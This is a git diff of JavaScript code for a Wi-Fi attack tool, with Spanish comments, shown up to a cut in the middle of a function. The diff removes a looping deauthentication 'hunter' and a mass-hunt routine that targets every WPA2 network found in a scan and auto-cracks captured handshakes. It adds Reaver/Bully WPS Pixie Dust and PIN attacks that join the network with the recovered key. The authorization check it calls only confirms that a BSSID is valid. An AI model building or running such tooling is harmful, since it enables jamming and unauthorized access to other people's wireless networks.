@@ -1406,45 +1406,12 @@ window.channelVerify = function (v) {
 // `.22000` + hashcat en UN paso por WinUSB (UAC). Fuente única para el panel
 // AIC, el cazador, el Modo IA y el auto-ataque: nadie duplica la conversión
 // canal→MHz ni la llamada. Éxito = `.cracked` real (backend), nunca simulado.
-window.runAicHandshake = async function (opts) {
-  log('[AIC] Ruta AIC Windows desactivada (migración a motor Linux WSL2).', 'warn');
-  return { success:false, message:'Ruta AIC Windows desactivada; usa motor Linux.' };
-};
+// (runAicHandshake: definido en el IIFE Linux al final del archivo)
 
 // Prepara el RT3070 para TX raw (netr28ux → WinUSB) con UAC. No toca la
 // alimentación ni hace kick FIRMWARE(8). Éxito REAL = `usb_raw_status` posterior.
 window.prepareTx = async function () {
-  if (window._usbPrepareRunning) return false;
-  if (window._usbPrepareAttempted) {
-    log('[usb-tx] Ya se intentó preparar TX en esta sesión; no se repite (recarga la app para reintentar).', 'warn');
-    return false;
-  }
-  window._usbPrepareAttempted = true;
-  window._usbPrepareRunning = true;
-  try {
-    log('[usb-tx] Preparando TX: netr28ux → WinUSB (saldrá UAC). El monitor/captura sigue en RT73.', 'warn');
-    const r = await window.__invoke('usb_raw_prepare');
-    log('[usb-tx] ' + ((r && r.message) || 'sin respuesta'), r && r.success ? 'warn' : 'error');
-    if (!(r && r.success)) return false;
-    const tries = parseInt(30) || 30;
-    for (let i = 0; i < tries; i++) {
-      await new Promise(res => setTimeout(res, 1500));
-      const st = await window.__invoke('usb_raw_status').catch(() => ({ success: false }));
-      if (st && st.success) {
-        window._usbAlive = true;
-        log('[usb-tx] ✅ RT3070 accesible por WinUSB: TX listo.', 'ok');
-        if (typeof renderHero === 'function') renderHero();
-        return true;
-      }
-    }
-    log('[usb-tx] Aún no accesible por WinUSB. Acepta el UAC / revisa C:\\Users\\Public\\uifipill_winusb_prepare.log', 'error');
-    return false;
-  } catch (e) {
-    log('[usb-tx] ' + e, 'error');
-    return false;
-  } finally {
-    window._usbPrepareRunning = false;
-  }
+  log('[legacy] prepareTx: retirado (flujo Linux-only).', 'warn'); return { success:false, message:'Ruta Windows AIC/USB retirada; usa motor Linux.' };
 };
 
 function hunterStatus(txt) {
@@ -1759,14 +1726,69 @@ listen('attack-completed', (event) => {
 
 // Salida directa de Linux (iw/wash/airodump/reaver): el backend la emite
 // línea a línea mientras la ejecuta; la consola la muestra en vivo.
+// airodump-ng redibuja la pantalla con ANSI (cursor home / clear); eso NO debe
+// apilarse como miles de líneas nuevas: se renderiza en un panel "pantalla" que
+// se sobrescribe en sitio, y no se vuelca al historial en cada frame.
+const _ANSI_RE = /\x1b\[[0-9;?]*[A-Za-z]/g;
+function _stripAnsi(s) { return String(s || '').replace(_ANSI_RE, ''); }
+function _isTuiFrameStart(line) {
+  // Inicio/refresh de pantalla de airodump-ng (cursor home / clear screen).
+  return /\x1b\[(?:2J|2;1H|1;1H|H|0J)/.test(line);
+}
+function _hasAnsi(line) { return /\x1b\[/.test(line); }
+let _linuxScreenMode = false;
+let _linuxScreenBuf = '';
+let _linuxScreenFlushQueued = false;
+let _linuxScreenLastLog = 0;
+let _linuxScreenLastTs = 0;
+function _flushLinuxScreen() {
+  _linuxScreenFlushQueued = false;
+  const cv = $('live-cv');
+  if (!cv) return;
+  const panelVisible = cv.style.display !== 'none' && $('tab-attack')?.classList.contains('active');
+  if (!panelVisible) return;
+  // Reemplaza el contenido (pantalla en sitio), no lo apila.
+  cv.textContent = '─ Salida en tiempo real (stdout/stderr del ataque) ─\n' + _linuxScreenBuf;
+  queueScroll(cv);
+}
+function _liveScreenAppend(line, isStart) {
+  const clean = _stripAnsi(line).replace(/\r/g, '');
+  // Nuevo frame: airodump usa cursor-home (2;1H/H) al refrescar.
+  if (isStart) _linuxScreenBuf = '';
+  _linuxScreenBuf += clean + '\n';
+  // Limita tamaño de pantalla viva (una pantalla de airodump es pequeña).
+  if (_linuxScreenBuf.length > 16000) _linuxScreenBuf = _linuxScreenBuf.slice(-12000);
+  _linuxScreenLastTs = Date.now();
+  if (_linuxScreenFlushQueued) return;
+  _linuxScreenFlushQueued = true;
+  _scheduleFlush(_flushLinuxScreen);
+}
 listen('linux-output', (ev) => {
   try {
     const p = (ev && ev.payload) || {};
     const line = String(p.line || '');
     if (!line) return;
     const isErr = p.stream === 'stderr';
-    log(`[linux${isErr ? ' err' : ''}] ${line}`, isErr ? 'warn' : 'linux');
-    liveAppend(line + '\n', isErr ? 'stderr' : 'stdout');
+    const frameStart = !isErr && _isTuiFrameStart(line);
+    // Modo pantalla: airodump refresca con ANSI; renderizamos en sitio.
+    // Se activa en un frame-start y se mantiene mientras sigan llegando
+    // líneas con ANSI (K/H/J/B/A/m...) propias del redibujado.
+    if (!isErr && (frameStart || (_linuxScreenMode && _hasAnsi(line) && (Date.now() - _linuxScreenLastTs) < 3000))) {
+      _linuxScreenMode = true;
+      _liveScreenAppend(line, frameStart);
+      // No spamear el historial: un resumen cada 5s como mucho.
+      const now = Date.now();
+      if (now - _linuxScreenLastLog > 5000) {
+        _linuxScreenLastLog = now;
+        const clean = _stripAnsi(line).trim();
+        if (clean) log('[linux] (pantalla en vivo) ' + clean.slice(0, 160), 'linux');
+      }
+      return;
+    }
+    // Salida normal (no TUI): va al historial y al panel en vivo.
+    if (_linuxScreenMode && (Date.now() - _linuxScreenLastTs) > 3000) _linuxScreenMode = false;
+    log(`[linux${isErr ? ' err' : ''}] ${_stripAnsi(line)}`, isErr ? 'warn' : 'linux');
+    liveAppend(_stripAnsi(line) + '\n', isErr ? 'stderr' : 'stdout');
   } catch (e) { /* la consola nunca debe romper el streaming */ }
 });
 
@@ -1807,186 +1829,20 @@ function startHunterAuthorized(bssid, ssid, channel) {
   hunterStatus('🐺 cazando…');
   log('[cazador] ACTIVO contra ' + bssid + (channel ? ' CH' + channel : '') + ' — deauth + captura en bucle; para con «Detener» o al capturar EAPOL.', 'warn');
   const gen = ++window._hunterGen;
-  if (window._linuxHunterCycle) { window._linuxHunter = true; window._linuxHunterCycle(gen); return; }
-  hunterCycle(gen);
+  if (!window._linuxHunterCycle) {
+    log('[cazador] Motor Linux no disponible; no hay cazador Npcap/Windows nativo.', 'error');
+    stopHunter('sin motor Linux');
+    return;
+  }
+  window._linuxHunter = true;
+  window._linuxHunterCycle(gen);
 }
 async function hunterCycle(gen) {
-  if (!window._hunterActive || window._hunterRunning || !window._hunterTarget) return;
-  if (gen == null) gen = window._hunterGen;
-  if (gen !== window._hunterGen) return;
-  window._hunterRunning = true;
-  const t = window._hunterTarget;
-  const cy = ++window._hunterCycle;
-  const stale = () => gen !== window._hunterGen || !window._hunterActive;
-  try {
-    // E0-30: NUNCA fabricar un cliente con clave falsa (su M2 lleva el MIC
-    // de esa clave inventada y jamás sirve para la clave real). Primero
-    // detectamos STAs reales asociadas al BSSID.
-    const rep = await window.__invoke('detect_adapters');
-    if (stale()) return;
-    const roles = window.uifipillPickRoles((rep && rep.adapters) || []);
-    const ad = roles.monitor;
-    if (!ad) {
-      // NO caer a list[0]: con solo un AIC8800 (managed) el cazador
-      // reintentaba cada 15 s contra una radio sin RX en monitor.
-      const any = roles.any;
-      const aic = window.uifipillIsAic(any);
-      // `[cazador] DETENIDO` = el cazador NPCAP no tiene radio; NO para el AIC.
-      log('[cazador] cazador Npcap sin radio' + (window._aicHuntActive ? '; el cazador AIC sigue' : '') +
-          ' (' + (roles.monitorReason || 'sin adaptador con modo monitor') + ').', 'info');
-      // keepAic=true: parar solo Npcap, NO matar el bucle `[cazador-aic]`.
-      stopHunter('sin radio de captura', true, true);
-      if (aic && t.ssid && window.channelToFreqMhz(t.channel)) {
-        // Única vía medida con AIC sola (2026-12-03): 1 paso por WinUSB.
-        hunterStatus('🤝 AIC handshake 1 paso');
-        if (window._autoHunt) { window.startAicHunter(t.bssid, t.ssid, t.channel); return; }
-        const r = await window.runAicHandshake({ bssid: t.bssid, ssid: t.ssid, channel: t.channel });
-        if (r && r.success) log('[cazador] AIC handshake OK' + (r.cracked ? ' · .cracked: ' + r.cracked : ''), 'ok');
-        return;
-      }
-      if (aic) {
-        log('[cazador] El AIC8800D80 no entrega RX en monitor (medido). Pulsa Atacar para el handshake ' +
-            '1 paso (necesita SSID y canal) o conecta un RT73 para capturar.', 'warn');
-      }
-      hunterStatus(aic ? '⚠ usa AIC 1 paso' : '⚠ sin radio de captura');
-      return;
-    }
-    if (roles.txManaged && ad.guid === roles.txManaged.guid) {
-      // Una sola radio: el RT3070 no puede ser monitor (Npcap) y TX (WinUSB) a
-      // la vez. Sin una segunda radio no hay captura + inyección simultáneas.
-      throw new Error('el RT3070 es la única radio monitor: añade una segunda radio (RT73) para capturar mientras el RT3070 inyecta');
-    }
-    const am = await window.__invoke('activate_monitor', { ifaceGuid: ad.guid, channel: t.channel || null });
-    if (stale()) return;
-    if (!(am && am.success)) {
-      log('[cazador] DETENIDO: no se pudo activar monitor en ' + (ad.chipset || ad.name || ad.guid) +
-          ': ' + ((am && am.message) || 'sin respuesta'), 'error');
-      hunterStatus('⚠ monitor no activa');
-      stopHunter('monitor no activa');
-      return;
-    }
-    if (t.channel >= 1) {
-      const sc = await window.__invoke('set_monitor_channel', { ifaceGuid: ad.guid, channel: t.channel });
-      if (stale()) return;
-      if (!(sc && sc.success)) {
-        log('[cazador] DETENIDO: el driver rechaza el canal ' + t.channel + ': ' +
-            ((sc && sc.message) || 'sin confirmación') + '. Sin canal no hay EAPOL posible.', 'error');
-        hunterStatus('⚠ driver no cambia canal');
-        stopHunter('driver no cambia canal');
-        return;
-      }
-    }
-    // Verificación real del canal por beacons (el readback OID es cacheado).
-    const vr = window.channelVerify(await window.__invoke('verify_channel_rf', { guid: ad.guid, secs: 3, bssid: t.bssid }));
-    if (stale()) return;
-    log('[cazador] verify_channel_rf: ' + vr.message, 'info');
-    if (!vr.success) {
-      log('[cazador] DETENIDO: no se pudo verificar RX: ' + vr.message, 'error');
-      hunterStatus('⚠ RX no verificable');
-      stopHunter('RX no verificable');
-      return;
-    }
-    if (!vr.rx_alive) {
-      // 0 tramas NO es "el AP está en otro canal": en un entorno con redes
-      // cercanas un monitor sano ve decenas de beacons en 3 s. Es RX muerto.
-      log('[cazador] DETENIDO: el monitor entrega 0 tramas (' + (ad.chipset || ad.name || ad.guid) +
-          '). No es un canal equivocado: no hay RX 802.11. Conecta un RT73 o pulsa Atacar para la vía AIC (1 paso).', 'error');
-      hunterStatus('⚠ monitor RX 0 tramas');
-      stopHunter('monitor sin RX');
-      return;
-    }
-    if (vr.target_hits > 0) {
-      window._hunterMissCycles = 0;
-    } else {
-      window._hunterMissCycles = (window._hunterMissCycles || 0) + 1;
-      if (window._hunterMissCycles >= MAX_CHANNEL_MISS_CYCLES) {
-        log('[cazador] DETENIDO: ' + window._hunterMissCycles + ' ciclos sin beacons del objetivo en CH' +
-            t.channel + ' (RX vivo: ' + vr.packets + ' tramas, dominante CH' + vr.dominant +
-            '). El AP puede estar en 5 GHz o en otro canal.', 'error');
-        hunterStatus('⚠ objetivo no visible');
-        stopHunter('objetivo no visible');
-        return;
-      }
-      log('[cazador] sin beacons del objetivo en CH' + t.channel + ' (RX vivo: ' + vr.packets +
-          ' tramas, dominante CH' + vr.dominant + ') — reintentando (' +
-          window._hunterMissCycles + '/' + MAX_CHANNEL_MISS_CYCLES + ').', 'warn');
-      return;
-    }
-    const cs = await window.__invoke('detect_clients', { ifaceGuid: ad.guid, bssid: t.bssid, durationSecs: 30 });
-    if (stale()) return;
-    const knownBssids = new Set((lastNets || []).map(n => String(n.bssid || '').toUpperCase()));
-    const clients = ((cs && cs.clients) || [])
-      .map(m => String(m).toUpperCase())
-      .filter(m => /^([0-9A-F]{2}:){5}[0-9A-F]{2}$/.test(m) && !knownBssids.has(m));
-    let broadcast = clients.length > 0 && (cy % 2 === 0);
-    if (!clients.length) {
-      // E0-30: no fabricar un cliente con clave falsa. Pero un STA idle (sin
-      // tramas Data en 30 s) es invisible para detect_clients: parar aquí
-      // (como antes, a los 3 ciclos) significaba NUNCA emitir el broadcast
-      // deauth que fuerza su reconexión → nunca llegaba M1/M2.
-      // P4 (2026-11-26): aunque no haya clientes detectados, igual emitimos
-      // deauth BROADCAST para forzar la reconexión de los STAs idle/asociados.
-      // P4-MEJORA (2026-11-26): límite máximo de cycles sin clientes para no
-      // quedarse patrolando indefinitely en un objetivo sin STAs asociables.
-      window._hunterNoClientCycles = (window._hunterNoClientCycles || 0) + 1;
-      if (window._hunterNoClientCycles >= MAX_NO_CLIENT_CYCLES) {
-        // Objetivo concluido: demasiados cycles sin STAs detectados.
-        // Auto-caza (decisión usuario 2026-11-27): NO detenerse. Seguir
-        // intentando desautenticar en bucle hasta capturar EAPOL o «Detener».
-        // El límite solo se usa para informar, no para parar la caza.
-        log('[cazador] ' + ((cs && cs.message) || 'sin clientes reales') +
-            ' — ' + window._hunterNoClientCycles + ' cycles seguidos sin STAs. ' +
-            'Auto-caza: SIGUE intentando deauth (solo para con «Detener»).', 'warn');
-        broadcast = true; // seguir con broadcast aunque no haya STAs detectadas
-      } else {
-        broadcast = true;
-      }
-      log('[cazador] ' + ((cs && cs.message) || 'sin clientes reales') +
-          ' — deauth BROADCAST igual (' + window._hunterNoClientCycles + '/' + MAX_NO_CLIENT_CYCLES + 'º): fuerza la reconexión de ' +
-          'los clientes idle.', 'warn');
-    } else {
-      window._hunterNoClientCycles = 0;
-      const sta = clients[0];
-      log('[cazador] ciclo ' + cy + ': cliente real ' + sta + ' → deauth ' + (broadcast ? 'BROADCAST' : 'dirigido a ' + sta) + ' + watcher EAPOL.', 'info');
-    }
-    // P4: deauth en CADA ciclo (dirigido si hay STA real, broadcast si no).
-    // Antes, con «sin clientes», el cazador no emitía deauth y el cliente idle
-    // jamás recibía M1/M2 → nunca había material EAPOL.
-    if (stale()) return; // no transmitir si el objetivo cambió durante detect_clients
-    log('[cazador] deauth ' + (broadcast ? 'BROADCAST' : 'dirigido a ' + clients[0]) + '.', 'info');
-    const r = await window.deauthBurst({ bssid: t.bssid, ssid: t.ssid, channel: t.channel, target_mac: broadcast ? null : clients[0], _hunter: true, sustained: true, watch_secs: 90 });
-    if (stale()) return;
-    const st = window._hunterStats || (window._hunterStats = { passes: 0, frames: 0, packets: 0, eapol: 0 });
-    st.passes += (r && r.passes) || 0;
-    st.frames += ((r && r.passes) || 0) * 2;
-    const mp = /\((\d+)\s+paquetes\)/.exec(String((r && r.message) || ''));
-    if (mp) st.packets += parseInt(mp[1]) || 0;
-    if (r && r.success) st.eapol++;
-    if (cy % 3 === 0) {
-      log('[cazador] RESUMEN ' + cy + ' ciclos · ' + st.passes + ' ráfagas · ' + st.frames +
-          ' frames con TXDONE · ' + st.packets + ' paquetes capturados · ' + st.eapol +
-          ' EAPOL · ' + (st.eapol ? 'material capturado' : 'sin material todavía'), 'info');
-    }
-    if (window._hunterPaused) log('[cazador] ciclo ' + cy + ' abortado por inicio de ataque (pausa).', 'info');
-    else if (window._hunterStopRequested) log('[cazador] ciclo ' + cy + ' abortado por Detener.', 'warn');
-    else log('[cazador] ciclo ' + cy + ' sin material' + (r && r.message ? ' · ' + String(r.message).slice(0, 120) : '') + '.', 'warn');
-  } catch (e) {
-    if (e && e.code === 'TX_NOT_WINUSB') {
-      log('[cazador] DETENIDO: ' + String(e), 'error');
-      hunterStatus('⚠ prepara TX (WinUSB)');
-      stopHunter('RT3070 no está en WinUSB');
-      return;
-    }
-    log('[cazador] error en ciclo ' + cy + ': ' + String(e) + '.', 'error');
-  } finally {
-    window._hunterRunning = false;
-    // Solo el ciclo vigente puede reprogramarse: un ciclo viejo (objetivo
-    // cambiado o caza detenida) no debe revivir el bucle ni repetir TX.
-    if (gen === window._hunterGen && window._hunterActive && !window._hunterStopRequested) {
-      window._hunterTimer = setTimeout(() => hunterCycle(gen), 15000);
-    }
-  }
+  // Legacy Npcap hunter retirado (flujo Linux-only).
+  if (!window._linuxHunterCycle) { stopHunter('sin motor Linux', true, true); return; }
+  return window._linuxHunterCycle(gen);
 }
+
 window.maybeAutoHunter = function () {
   // M-09 (decisión del usuario 2026-11-23): NO reanudar la caza al abrir la
   // app ni tras reiniciar Windows. Se conserva el nombre de la función para
@@ -2006,96 +1862,7 @@ window.addEventListener('beforeunload', function () {
 
 // E0-29: caza masiva DINÁMICA. Los objetivos NO son una lista fija: salen del
 // scan_wifi real, así que funciona con cualquier red presente en el entorno.
-window.huntAllNetworks = async function () {
-  if (window._huntAllRunning) { log('[cazador-masivo] ya hay una pasada en curso.', 'warn'); return { ok: false }; }
-  if (attackIsBusy() || window._simpleOrchestrating) {
-    log('[cazador-masivo] hay un ataque en curso; se omite para no solapar TX.', 'warn');
-    return { ok: false };
-  }
-  window._huntAllRunning = true;
-  window._huntAllStop = false;
-  try {
-    const rep = await window.__invoke('detect_adapters');
-    const roles = window.uifipillPickRoles((rep && rep.adapters) || []);
-    const ad = roles.monitor;
-    const scan = await window.__invoke('linux_scan_networks');
-    const all = ((scan && scan.networks) || []).filter(n => n && n.bssid && /WPA2|WPA/i.test(n.security || '') && Number(n.channel) > 0);
-    log('[cazador-masivo] ' + all.length + ' redes WPA2 del scan (cualquier red, sin lista fija).', 'info');
-    let ok = 0, fail = 0;
-
-    if (!ad) {
-      // 2026-12-03: sin monitor (AIC8800D80 sola) la única vía MEDIDA es el
-      // handshake de 1 paso por WinUSB. Cada red eleva UAC una vez.
-      if (!window.uifipillIsAic(roles.any)) throw new Error('sin adaptador con modo monitor');
-      log('[cazador-masivo] sin monitor; AIC8800D80: handshake de 1 paso por red (UAC por objetivo).', 'warn');
-      for (const n of all) {
-        if (window._huntAllStop || window._simpleStop) { log('[cazador-masivo] detenido por el usuario.', 'warn'); break; }
-        if (!n.ssid || !window.channelToFreqMhz(n.channel)) {
-          fail++;
-          log('[cazador-masivo] ' + n.bssid + ': sin SSID/canal utilizable (red oculta o canal raro).', 'warn');
-          continue;
-        }
-        if (!(await window.ensureAttackTargetAuthorized({ bssid: n.bssid, ssid: n.ssid, channel: n.channel, source: 'huntAllNetworks/aic' }))) {
-          fail++;
-          log('[cazador-masivo] ' + (n.ssid || n.bssid) + ': omitida: objetivo sin BSSID válido.', 'warn');
-          continue;
-        }
-        const r = await window.runAicHandshake({ bssid: n.bssid, ssid: n.ssid, channel: n.channel });
-        if (r && r.success && r.hash22000) {
-          ok++;
-          log('[cazador-masivo] ⚡ ' + n.ssid + ': .22000 → ' + r.hash22000 + (r.cracked ? ' · .cracked: ' + r.cracked : ''), 'ok');
-        } else {
-          fail++;
-          log('[cazador-masivo] ' + n.ssid + ': sin material (' + String((r && r.message) || '?').slice(0, 90) + ')', 'warn');
-        }
-      }
-      log('[cazador-masivo] FIN: ' + ok + ' con material, ' + fail + ' sin material.', 'info');
-      return { ok: true, captured: ok, failed: fail, total: all.length };
-    }
-
-    for (let i = 0; i < all.length; i++) {
-      if (window._huntAllStop || window._simpleStop) { log('[cazador-masivo] detenido por el usuario.', 'warn'); break; }
-      const n = all[i];
-      try {
-        if (!(await window.ensureAttackTargetAuthorized({ bssid: n.bssid, ssid: n.ssid, channel: n.channel, source: 'huntAllNetworks/monitor' }))) {
-          fail++;
-          log('[cazador-masivo] ' + (n.ssid || n.bssid) + ': omitida: objetivo sin BSSID válido.', 'warn');
-          continue;
-        }
-        await window.__invoke('activate_monitor', { ifaceGuid: ad.guid, channel: n.channel });
-        await window.__invoke('set_monitor_channel', { ifaceGuid: ad.guid, channel: n.channel });
-        // El gatillo de cliente falso (wifi_probe_trigger) está RETIRADO: su M2
-        // no es crackeable. Se exige un cliente REAL antes de deautenticar.
-        let target = null;
-        try {
-          const cs = await window.__invoke('detect_clients', { ifaceGuid: ad.guid, bssid: n.bssid, durationSecs: 15 });
-          const known = new Set(all.map(x => String(x.bssid || '').toUpperCase()));
-          target = ((cs && cs.clients) || []).map(m => String(m).toUpperCase())
-            .find(m => /^([0-9A-F]{2}:){5}[0-9A-F]{2}$/.test(m) && !known.has(m)) || null;
-        } catch (e) { log('[cazador-masivo] detect_clients: ' + e, 'warn'); }
-        if (!target) {
-          fail++;
-          log('[cazador-masivo] ' + (i + 1) + '/' + all.length + ' ' + n.ssid + ': sin clientes reales (no se fabrica material).', 'warn');
-          continue;
-        }
-        const burst = await window.deauthBurst({ bssid: n.bssid, ssid: n.ssid, channel: n.channel, target_mac: target, _hunter: false, sustained: false, watch_secs: 60 });
-        const hashFile = burst && burst.output_file;
-        const hashes = parseInt(burst && burst.hashes || 0) || 0;
-        if (hashFile && /\.22000$/i.test(hashFile) && hashes > 0) {
-          ok++;
-          log('[cazador-masivo] ⚡ ' + n.ssid + ': ' + hashes + ' hash(es) → ' + hashFile, 'ok');
-          await autoCrackHandshake(hashFile, n.ssid, n.bssid);
-        } else {
-          fail++;
-          log('[cazador-masivo] ' + n.ssid + ': sin EAPOL/hash (' + String((burst && burst.message) || 'sin material').slice(0, 90) + ')', 'warn');
-        }
-      } catch (e) { fail++; log('[cazador-masivo] ' + n.ssid + ': ' + e, 'error'); }
-    }
-    try { await window.__invoke('restore_managed', { ifaceGuid: ad.guid }); } catch (e) {}
-    log('[cazador-masivo] FIN: ' + ok + ' con material, ' + fail + ' sin material. Radio en managed.', 'info');
-    return { ok: true, captured: ok, failed: fail, total: all.length };
-  } finally { window._huntAllRunning = false; }
-};
+// (huntAllNetworks: definido en el IIFE Linux al final del archivo)
 
 // Devolver la radio a managed al terminar un ataque (si quedó en monitor).
 async function restoreRadioAfterAttack() {
@@ -2620,6 +2387,109 @@ function linuxSeconds(key, fallback) {
   const v = window._appConfig && window._appConfig.linux && window._appConfig.linux[key];
   const n = parseInt(v, 10);
   return Number.isFinite(n) && n > 0 ? Math.max(20, Math.min(3600, n)) : fallback;
+}
+async function ensureAppConfig() {
+  if (!window._appConfig) window._appConfig = await window.__invoke('get_app_config');
+  return window._appConfig;
+}
+function captureRoundSeconds(key, fallback) {
+  const cr = window._appConfig && window._appConfig.linux && window._appConfig.linux.captureRoundSeconds;
+  const n = parseInt(cr && cr[key], 10);
+  return Number.isFinite(n) && n >= 20 && n <= 600 ? n : fallback;
+}
+/** Intentos WPS Linux desde config (`wps.pixieAuto`, `wps.pbcFirst`, `linux.*Seconds`). */
+function buildLinuxWpsAttempts(opts = {}) {
+  const manualPin = opts.manualPin || null;
+  const shortPhase = !!opts.shortPhase;
+  const wps = (window._appConfig && window._appConfig.wps) || {};
+  const pixieAuto = wps.pixieAuto !== false;
+  const pbcFirst = wps.pbcFirst !== false;
+  const reaverSecs = shortPhase
+    ? linuxSeconds('autoReaverSeconds', linuxSeconds('pixiewpsSeconds', 120))
+    : linuxSeconds('reaverSeconds', 300);
+  const bullySecs = shortPhase
+    ? linuxSeconds('autoReaverSeconds', linuxSeconds('pixiewpsSeconds', 120))
+    : linuxSeconds('bullySeconds', 300);
+  const attempts = [];
+  if (manualPin) {
+    if (pixieAuto) {
+      attempts.push({ tool: 'reaver', pin: manualPin, pixie: true, seconds: reaverSecs, label: `Reaver PIN manual ${manualPin} + Pixie` });
+    }
+    attempts.push({ tool: 'reaver', pin: manualPin, pixie: false, seconds: reaverSecs, label: `Reaver PIN manual ${manualPin}` });
+    if (!shortPhase) {
+      attempts.push({ tool: 'bully', pin: manualPin, pixie: false, seconds: bullySecs, label: `Bully PIN manual ${manualPin}` });
+    }
+  } else {
+    if (pixieAuto) {
+      attempts.push({
+        tool: 'reaver', pin: null, pixie: true, seconds: reaverSecs,
+        label: shortPhase ? 'Reaver Pixie (preflight autoReaver)' : 'Reaver Pixie Dust',
+      });
+    }
+    attempts.push({
+      tool: 'reaver', pin: null, pixie: false, seconds: reaverSecs,
+      label: shortPhase ? 'Reaver PIN (preflight autoReaver)' : 'Reaver PIN sin Pixie (2a pasada)',
+    });
+    if (!shortPhase) {
+      attempts.push({ tool: 'bully', pin: null, pixie: false, seconds: bullySecs, label: 'Bully online' });
+    }
+  }
+  return { attempts, pbcFirst, pixieAuto };
+}
+/**
+ * Fase WPS en motor Linux. Devuelve `{ cracked: true }` solo si hay PSK (éxito E2E).
+ */
+async function runLinuxWpsPhase({ bssid, ssid, ch, attempts, pbcFirst }) {
+  if (pbcFirst) {
+    log('[WPS] pbcFirst (config): reaver/bully en Linux no implementan PBC; se continúa con Pixie/PIN.', 'info');
+  }
+  let pinOnly = false;
+  for (const at of attempts) {
+    if (window._simpleStop || pinOnly) break;
+    const toolLabel = at.tool === 'bully' ? 'bully' : 'reaver';
+    log(`[WPS] (Linux) ${toolLabel} ${at.label} contra ${ssid || bssid} CH${ch || '?'}…`, 'warn');
+    updateProgress && updateProgress(10, `WPS Linux (${toolLabel}): ${at.label}…`);
+    try {
+      const wr = at.tool === 'bully'
+        ? await window.__invoke('linux_bully_auto', { bssid, channel: ch || 0, pin: at.pin, pixie: at.pixie, seconds: at.seconds })
+        : await window.__invoke('linux_reaver_auto', { bssid, channel: ch || 0, pin: at.pin, pixie: at.pixie, seconds: at.seconds });
+      if (wr && wr.output) {
+        try { logToolOutput(toolLabel, wr.output, wr.success ? 'ok' : 'info'); } catch (e) { /* consola */ }
+        try { renderWpsResult(wr.output); } catch (e) { /* panel */ }
+      }
+      if (wr && wr.pin) {
+        const pinEl = $('mx-pin');
+        if (pinEl && !pinEl.value) pinEl.value = wr.pin;
+      }
+      if (wr && wr.psk) {
+        log('[WPS] ' + (wr.message || 'PSK obtenida'), 'ok');
+        try { await window.__invoke('wifi_connect', { ssid, password: wr.psk, bssid }); } catch (e) { /* best-effort */ }
+        if (typeof setAttackResultBanner === 'function') setAttackResultBanner('ok', 'PSK recuperada por WPS (Linux): ' + wr.psk);
+        try { flowResult('PSK recuperada por WPS (Linux): ' + wr.psk); } catch (e) {}
+        return { cracked: true };
+      }
+      if (wr && wr.pin) {
+        log(`[WPS] PIN obtenido (${at.label}): ${wr.pin}`, 'ok');
+        pinOnly = true;
+      } else {
+        log(`[WPS] Sin PIN/PSK (${at.label}): ` + (wr?.message || 'sin resultado'), 'warn');
+      }
+    } catch (e) {
+      log(`[WPS] ${toolLabel} Linux fallo (${at.label}): ` + e, 'warn');
+    }
+  }
+  return { cracked: false };
+}
+
+/** Args Tauri v2 para crack_plan_preview / crack_plan_run_bg (hash_file → hashFile). */
+function crackPlanInvokeArgs(hashFile, ssid, bssid, opts = {}) {
+  return {
+    hashFile: String(hashFile || ''),
+    ssid: ssid || '',
+    bssid: bssid || '',
+    externalGenerator: opts.externalGenerator != null ? opts.externalGenerator : null,
+    bounded: opts.bounded !== false,
+  };
 }
 function clearAutoMeasureTimer() {
   if (window._autoMeasureTimer !== null && window._autoMeasureTimer !== undefined) {
@@ -3632,15 +3502,6 @@ window.showTab('scan');
 // Auto-scan con manejo de errores - no bloquea el inicio
 setTimeout(async () => {
     try {
-        // 2026-12-04: si una captura AIC anterior dejo el dongle en WinUSB, la
-        // antena no aparece como WiFi (netsh=0). Restaurar vendor ANTES de
-        // escanear. Solo actua si hace falta (idempotente); sin exito simulado:
-        // el backend verifica el binding real y devuelve success honesto.
-        try {
-            const rr = await window.__invoke('aic_vendor_restore');
-            if (rr && rr.success) log('[antena] ' + rr.message, 'ok');
-            else if (rr && rr.message && !/no encontrado|no encontrados/i.test(rr.message)) log('[antena] ' + rr.message, 'warn');
-        } catch (e) { console.error('Restauración vendor AIC falló:', e); }
         // 2026-12-03: arranque automático + reintentos; NO espera a que el
         // usuario pulse «Escanear».
         await window.autoScanOnStartup();
@@ -3818,220 +3679,16 @@ window.setAutoHunt = function (on) {
 // + `_aicBusy` garantizan una sola captura AIC a la vez (un solo UAC reutilizado).
 window._aicHuntActive = false;
 window._aicHuntStopRequested = false;
-window.startAicHunter = function (bssid, ssid, channel) {
-  if (window._aicHuntActive) return false; // ya cazando AIC hacia este objetivo
-  // F3 cont.88: no rearmar por reanudación vieja tras Detener.
-  if (window._aicHuntStopRequested || window._aicCancelRequested || window._simpleStop || window._hunterStopRequested) return false;
-  const freq = window.channelToFreqMhz(channel);
-  if (!freq) return false;
-  const band = freq >= 4900 ? '5 GHz' : '2.4 GHz';
-  window._aicHuntActive = true;
-  window._aicHuntStopRequested = false;
-  window._aicCancelRequested = false;
-  // Si el cazador se reinicia tras un ataque (maybeStartAutoHunt), ya NO esta
-  // pausado: limpiar _hunterPaused evita que pauseHunterForAttack haga early
-  // return en el siguiente ataque (bug de contencion).
-  window._hunterPaused = false;
-  window._hunterPausedAic = false;
-  window._aicHuntTarget = { bssid, ssid, channel };
-  log('[cazador-aic] MODO AUTOMÁTICO AIC8800D80: ' + (ssid || '') + ' ' + bssid + ' CH' + channel +
-      ' · ' + band + ' (' + freq + ' MHz). Bucle re-deauth + captura hasta M1+M2/PMKID, «Detener» o 3 intentos seguidos sin efecto.', 'warn');
-  (async () => {
-    const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
-    // Sin tope de intentos por defecto (decisión usuario 2026-12-10): si
-    // «automático» está marcado, el cazador NO finaliza hasta pulsar Detener
-    // (o lograr material, o 3 intentos seguidos con deauth sin efecto —
-    // tope 1.0.105 aprobado por el usuario tras verlo en bucle inútil).
-    // Solo un _aicHuntMaxAttempts explícito >0 pone otro límite.
-    // `_aicHuntPauseMs` configura la pausa entre intentos.
-    const maxAttempts = (typeof window._aicHuntMaxAttempts === 'number' && window._aicHuntMaxAttempts > 0) ? window._aicHuntMaxAttempts : Infinity;
-    let pauseMs = (typeof window._aicHuntPauseMs === 'number' && window._aicHuntPauseMs >= 0) ? window._aicHuntPauseMs : 5000;
-    let attempt = 0;
-    // Intentos que SÍ produjeron material (.22000 con hash). Sin esto el cierre
-    // decía «sin material crackeable» aunque se hubiera capturado EAPOL
-    // (medido 2026-12-07: vodafone/TP-Link capturaron y el mensaje mentía).
